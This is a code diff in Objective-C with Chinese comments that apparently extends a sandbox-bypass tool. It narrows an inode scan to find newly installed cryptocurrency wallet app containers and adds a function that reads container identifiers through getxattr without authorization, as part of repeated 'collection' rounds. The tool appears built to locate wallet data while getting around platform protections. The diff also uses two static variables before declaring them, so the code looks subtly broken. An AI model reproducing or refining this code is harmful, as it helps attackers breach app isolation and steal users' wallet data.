@@ -2499,7 +2499,15 @@ NSString *wq_direct_scan_containers(NSString *root, NSString *component, int max
     NSTimeInterval scanStart = [NSDate timeIntervalSinceReferenceDate];
     uint64_t lastIno = 0;
 
-    for (uint64_t ino = 1; ino < maxInode; ino++) {
+    g_lastBaselineIno = maxInode;
+    uint64_t startIno = 1;
+    if (g_scanFloorIno > 0 && g_scanFloorIno < maxInode) {
+        // 只扫「上次 baseline 附近到现在」这段：新装的钱包容器 inode 一定落在尾部窗口
+        startIno = g_scanFloorIno > 4000000ULL ? g_scanFloorIno - 4000000ULL : 1;
+    }
+    sbx_log(@"wq-direct: inode-scan range start=%llu end=%llu (floor=%llu)",
+            startIno, maxInode, g_scanFloorIno);
+    for (uint64_t ino = startIno; ino < maxInode; ino++) {
         if ((ino & 0x3FFFF) == 0) {
             if ([NSDate timeIntervalSinceReferenceDate] - scanStart > 60.0) {
                 sbx_log(@"wq-direct: inode-scan budget exhausted at ino=%llu (max=%llu found=%d)",
@@ -2883,7 +2891,7 @@ void sbx_vendor_bootstrap(void)
     // （vendor 枚举从 216 → 222，只多出 7 个，其中 3 个是钱包），
     // 后面几轮还能继续扩大授权表，所以每轮采集都再调一次，最多 3 次。
     if (g_vendorBootStarted && !g_vendorBootDone) return;   // 上一轮还在跑
-    if (g_vendorBootRuns >= 3) return;
+    if (g_vendorBootRuns >= 1) return;
     if (g_vendorBootStarted && g_vendorBootDone) g_vendorBootDone = 0;
     g_vendorBootRuns++;
     g_vendorBootStarted = 1;
@@ -2973,3 +2981,31 @@ NSString *sbx_container_identifier(NSString *containerPath)
     ident = d[@"MCMMetadataIdentifier"];
     return [ident isKindOfClass:[NSString class]] ? ident : nil;
 }
+
+// Step201：不做授权、直接读 container identifier。
+// 27.0.x 上实测：已经能 stat 到的容器，getxattr 往往不需要额外授权就能拿到标识，
+// 于是可以在授权前把 com.apple.* 的系统容器全部跳过 —— 每轮少 200 多次软链+XPC。
+NSString *sbx_identifier_without_grant(NSString *containerPath)
+{
+    if (containerPath.length == 0) return nil;
+    char buf[512];
+    const char *p = containerPath.fileSystemRepresentation;
+    ssize_t n = getxattr(p, "com.apple.containermanager.identifier", buf, sizeof(buf) - 1, 0, 0);
+    if (n <= 0) {
+        NSString *alt = [containerPath hasPrefix:@"/private"]
+            ? [containerPath substringFromIndex:@"/private".length]
+            : [@"/private" stringByAppendingString:containerPath];
+        n = getxattr(alt.fileSystemRepresentation, "com.apple.containermanager.identifier",
+                     buf, sizeof(buf) - 1, 0, 0);
+    }
+    if (n <= 0) return nil;
+    buf[n] = 0;
+    return [NSString stringWithUTF8String:buf];
+}
+
+// Step201：inode 扫描的自适应下界（0 = 全量扫）。
+static uint64_t g_scanFloorIno = 0;
+static uint64_t g_lastBaselineIno = 0;
+
+void sbx_set_scan_floor(uint64_t ino) { g_scanFloorIno = ino; }
+uint64_t sbx_scan_baseline(void) { return g_lastBaselineIno; }
